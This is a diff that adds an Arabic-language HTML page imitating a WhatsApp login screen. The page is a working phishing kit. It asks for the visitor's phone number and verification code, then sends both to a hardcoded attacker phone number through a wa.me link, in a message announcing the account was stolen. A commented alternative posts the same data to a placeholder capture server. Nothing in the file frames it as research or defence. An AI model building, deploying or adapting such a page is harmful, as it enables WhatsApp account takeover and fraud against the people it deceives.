@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ar">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>واتساب - تسجيل الدخول</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #e5ddd5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .login-box {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+            text-align: center;
+            width: 300px;
+        }
+
+        h2 {
+            color: #075e54;
+        }
+
+        input {
+            width: 100%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            box-sizing: border-box;
+        }
+
+        button {
+            width: 100%;
+            padding: 10px;
+            background-color: #25D366;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background-color: #128C7E;
+        }
+
+        .note {
+            font-size: 12px;
+            color: #666;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+
+<body>
+
+    <div class="login-box">
+        <h2>WhatsApp</h2>
+        <p>أدخل رقم هاتفك لاستقبال كود التحقق</p>
+        <input type="text" id="phone" placeholder="الرقم (مثال: 201000000000)" required>
+        <input type="text" id="otp" placeholder="كود التحقق (6 أرقام)">
+        <button onclick="sendData()">تسجيل الدخول</button>
+        <p class="note">سيتم إرسال الكود إلى رقمك...</p>
+    </div>
+
+    <script>
+        function sendData() {
+            var phone = document.getElementById('phone').value;
+            var otp = document.getElementById('otp').value;
+
+            if (phone === "" || otp === "") {
+                alert("الرجاء إدخال جميع الحقول");
+                return;
+            }
+
+            // إرسال البيانات عبر واتساب إلى رقمك
+            var yourNumber = "201038469171"; // استبدل هذا برقم هاتفك مع مفتاح الدولة
+            var message = "تم سرقة حساب واتساب! \nرقم الهاتف: " + phone + "\nكود التحقق: " + otp;
+            var url = "https://wa.me/" + yourNumber + "?text=" + encodeURIComponent(message);
+
+            window.location.href = url;
+
+            // أو يمكنك استخدام AJAX لإرسال البيانات إلى خادم خاص بك بدلاً من هذا
+            // fetch('https://your-server.com/capture', { method: 'POST', body: JSON.stringify({phone, otp}) });
+        }
+    </script>
+
+</body>
+
+</html>
